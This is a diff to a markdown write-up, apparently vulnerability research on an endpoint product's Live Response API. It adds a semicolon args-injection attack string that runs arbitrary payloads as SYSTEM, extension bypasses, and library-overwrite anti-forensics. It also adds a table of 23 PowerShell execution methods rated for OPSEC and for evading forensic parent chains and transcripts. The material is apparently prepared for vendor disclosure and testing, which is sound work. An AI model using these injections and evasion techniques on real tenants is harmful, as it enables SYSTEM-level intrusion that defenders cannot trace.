@@ -7,7 +7,7 @@
 4. [Forbidden Character Matrix](#4-forbidden-character-matrix)
 5. [Extension Bypass](#5-extension-bypass)
 6. [Multi-Command Execution](#6-multi-command-execution)
-7. [15 Execution Methods](#7-15-execution-methods)
+7. [23 Execution Methods](#7-23-execution-methods)
 8. [Random Script / Library Hijacking](#8-random-script--library-hijacking)
 9. [Transcript Side Channel](#9-transcript-side-channel)
 10. [Args Stress Tests](#10-args-stress-tests)
@@ -88,6 +88,28 @@ Single API call: Commands=[RunScript1, RunScript2, ..., RunScript5]
 - Up to 5 RunScript commands in one API call
 - All execute sequentially on target
 - **Files**: `iter15e_exec_bypasses.ps1` P1_F, P1_G
+
+### Method I: Semicolon Args Injection — ZERO UPLOAD (Finding 45, CRITICAL CVSS 9.1)
+```
+RunScript(ScriptName=<ANY_existing_library_script>, Args="; <payload> #")
+```
+- **No Library upload required** — uses any existing tenant .ps1 as vehicle
+- The `;` in Args breaks out of the argument context in the PowerShell wrapper
+- Commands after `;` run as separate statements as `NT AUTHORITY\SYSTEM`
+- The `#` at the end comments out the wrapper's closing `}"` (prevents parse error)
+- **Root cause**: `RunPsScript.dll` uses `CreateProcessA` + native C++ string concat, no PS escaping
+- **Zero AMSI**: `AmsiScanBuffer` not imported in `RunPsScript.dll`
+- **FullLanguage**: Hardcoded in wrapper, cannot be blocked externally
+- **Evidence**: P1_01-P1_08 in `tests/results/msrc_verify_v2_20260323_010753.json`
+- **Injection variants**: `;`, `|`, `$()`, `$var` — all confirmed
+
+**Attack pattern:**
+```
+API Args field: "; whoami; hostname; IEX(B64(arbitrary_payload)) #"
+Wrapper becomes: & 'ExistingScript.ps1' ; whoami; hostname; IEX(...) #}"
+                                        ^-- ';' breaks out of arg context
+                                                                    ^-- '#' neutralizes }"
+```
 
 ---
 
@@ -217,7 +239,7 @@ Files uploaded to Library API with non-.ps1 extensions still execute as PowerShe
 
 ## 6. Multi-Command Execution
 
-### Dual RunScript (P1_F)
+### Dual RunScript (Test 13.01)
 ```json
 {
   "Commands": [
@@ -226,42 +248,78 @@ Files uploaded to Library API with non-.ps1 extensions still execute as PowerShe
   ]
 }
 ```
-Both execute sequentially in single API call. Proven in iter15e.
+Both execute sequentially in single API call. Proven in iter15e and ultimate_stress 13.01.
 
-### 5x RunScript (P1_G)
+### 5x RunScript (Test 13.02)
 Five RunScript commands in one call — all ACCEPTED and execute.
 
-### Triple Chain: PutFile + RunScript + GetFile (A24)
+### PutFile + RunScript Chain (Test 13.03)
+PutFile drops library file to target disk, RunScript executes it — both in single API call.
+
+### Triple Chain: PutFile + RunScript + GetFile (Test 13.04)
 All three LR command types in one call — ACCEPTED.
+
+### Library Hijack (Test 13.05)
+Pick any existing .ps1 in tenant library and execute it with injected Args.
+
+### Extension Bypass .py (Test 13.06)
+Upload a B64 executor as `.py` — API accepts and executes as PowerShell.
+
+### Extension Bypass .txt (Test 13.07)
+Upload a probe as `.txt` — API accepts and executes as PowerShell.
+
+### Library Overwrite Anti-Forensics (Test 13.08)
+Overwrite existing library file (`OverrideIfExists=true`) — SHA changes, zero Advanced Hunting trace.
 
 ---
 
-## 7. 15 Execution Methods
+## 7. 23 Execution Methods
 
-All tested via B64 executor (`st3_b64exec.ps1`). Results from iter15e on ws2 (Win10) and fs1 (Server 2022):
+All tested via B64 executor (`executor_b64.ps1`). Canonical test IDs reference `tests/ultimate_stress.ps1` Sections 11-12.
 
-### Direct Methods (run in same PS process)
-| # | Method | Code | Result |
-|---|--------|------|--------|
-| M1 | Direct PowerShell | `Write-Output $(whoami)` | OK |
-| M2 | ScriptBlock::Create | `$sb=[SB]::Create('hostname'); & $sb` | OK |
-| M3 | Invoke-Expression | `IEX 'Get-Date -Format o'` | OK |
-| M10 | Reflection Assembly | `Add-Type -TypeDefinition "..." -Language CSharp` | OK |
-| M11 | File write + dot-source | `'code' \| Set-Content $f; . $f` | OK |
-| M12 | Dot-source inline SB | `. ([SB]::Create('Write-Output OK'))` | OK |
+### Direct / In-Process Methods (Section 11 — run in same PS process)
 
-### Indirect Methods (spawn new process, break forensic chain)
-| # | Method | Code | Result |
-|---|--------|------|--------|
-| M4 | cmd.exe /c | `& cmd.exe /c 'echo OK'` | OK |
-| M5 | Nested powershell.exe | `& powershell.exe -NoP -C 'Write-Output OK'` | OK |
-| M6 | .NET Process::Start | `[Diagnostics.Process]::Start($psi)` | OK |
-| M7 | WMI Win32_Process.Create | `([wmiclass]"Win32_Process").Create(...)` | OK |
-| M8 | Start-Process | `Start-Process cmd.exe -ArgumentList '/c ...'` | OK |
-| M9 | EncodedCommand | `powershell.exe -EncodedCommand $b64` | OK |
-| M13 | WScript.Shell COM | `(New-Object -COM WScript.Shell).Run(...)` | OK |
-| M14 | Scheduled Task | `schtasks /create ... /run` | OK |
-| M15 | Service creation | `sc.exe create ... start` | OK |
+| # | Method | Test ID | Marker | Technique | OPSEC |
+|---|--------|---------|--------|-----------|-------|
+| M1 | Direct Write-Output | 11.01 | `M1_DIRECT` | Native PowerShell `Write-Output` — baseline | Lowest |
+| M2 | ScriptBlock::Create + Invoke | 11.02 | `M2_SCRIPTBLOCK` | `[ScriptBlock]::Create($code)` then `& $sb` | Medium — avoids IEX logging |
+| M3 | Invoke-Expression (IEX) | 11.03 | `M3_IEX` | `Invoke-Expression $code` — classic eval | Low — logged by ScriptBlock logging |
+| M4 | Add-Type C# in-memory | 11.04 | `M4_ADDTYPE` | `Add-Type -TypeDefinition $csharp` — compiles + invokes C# | High — runs as .NET, not PS |
+| M5 | File write + dot-source | 11.05 | `M5_FILE_DOTSOURCE` | Write PS to temp file, `. $file` to execute | Low — file on disk |
+| M6 | Dot-source inline ScriptBlock | 11.06 | `M6_DOTSOURCE_INLINE` | `. ([ScriptBlock]::Create($code))` — no file | Medium — same process |
+| M7 | P/Invoke kernel32 | 11.07 | `M7_PINVOKE` | `Add-Type` with `[DllImport("kernel32")]` — calls `GetCurrentProcessId` | High — native API |
+| M8 | P/Invoke ntdll | 11.08 | `M8_NTDLL` | `Add-Type` with `[DllImport("ntdll")]` — calls `NtQueryInformationProcess` | High — deep native API |
+| M9 | CSharpCodeProvider | 11.09 | `M9_CSHARP` | `CSharpCodeProvider.CompileAssemblyFromSource` — runtime compilation | High — separate compiler |
+| M10 | DynamicMethod IL emit | 11.10 | `M10_IL` | `System.Reflection.Emit.DynamicMethod` — raw IL bytecode | Highest — no source code |
+| M11 | Environment variable IEX | 11.11 | `M11_ENV` | `[Environment]::SetEnvironmentVariable` then `IEX $env:VAR` | Medium — indirect execution |
+| M12 | Runspace / PowerShell API | 11.12 | `M12_RUNSPACE` | `[PowerShell]::Create()` in new `RunspaceFactory` runspace | High — isolated execution |
+
+### Indirect / Process Spawn Methods (Section 12 — new process, breaks forensic chain)
+
+| # | Method | Test ID | Marker | Technique | OPSEC |
+|---|--------|---------|--------|-----------|-------|
+| M13 | cmd.exe /c | 12.01 | `M13_CMD` | `& cmd.exe /c "echo ..."` — native Windows shell | Medium — new cmd.exe child |
+| M14 | Nested powershell.exe | 12.02 | `M14_NESTED` | `& powershell.exe -NoP -C $code` — child PS process | Low — visible PS spawn |
+| M15 | EncodedCommand | 12.03 | `M15_ENCODED` | `powershell.exe -EncodedCommand $b64` — B64 payload | Medium — encoded but PS spawn |
+| M16 | Process::Start | 12.04 | `M16_PROC` | `[Diagnostics.Process]::Start($psi)` with redirected output | Medium — .NET process API |
+| M17 | WMI Win32_Process.Create | 12.05 | `M17_WMI` | `([wmiclass]"Win32_Process").Create($cmd)` — WMI provider | High — indirect, different parent |
+| M18 | Start-Process | 12.06 | `M18_START` | `Start-Process cmd.exe -ArgumentList "/c ..."` — cmdlet | Medium — standard cmdlet |
+| M19 | WScript.Shell COM | 12.07 | `M19_WSCRIPT` | `(New-Object -COM WScript.Shell).Run($cmd)` — COM object | High — COM-based spawn |
+| M20 | CIM Win32_Process.Create | 12.08 | `M20_CIM` | `Invoke-CimMethod -ClassName Win32_Process -MethodName Create` | High — CIM provider |
+| M21 | Background Job (Start-Job) | 12.09 | `M21_JOB` | `Start-Job -ScriptBlock { ... } \| Wait-Job \| Receive-Job` | Medium — separate runspace |
+| M22 | mshta.exe | 12.10 | `M22_MSHTA` | `mshta.exe "javascript:..."` — HTML Application host | High — LOLBin |
+| M23 | ThreadPool QueueUserWorkItem | 12.11 | `M23_THREADPOOL` | `[Threading.ThreadPool]::QueueUserWorkItem($callback)` | High — async thread |
+
+### Method Summary
+
+**12 direct** + **11 indirect** = **23 total execution methods**, all confirmed runnable under Live Response's `NT AUTHORITY\SYSTEM` context with `FullLanguage` mode. None are blocked by AMSI (F55), CLM (F50/F56), or ExecutionPolicy (F53).
+
+Key observations:
+- All 23 methods run without restriction — no sandbox enforcement
+- Process-spawn methods (M13-M23) break the `SenseIR.exe → powershell.exe` parent chain
+- WMI/CIM methods (M17, M20) create processes under `wmiprvse.exe` — different parent tree
+- IL emit (M10) executes raw bytecode with no PowerShell source on disk or in memory
+- Runspace (M12) creates an isolated execution context invisible to the outer session's transcript
 
 ---
 
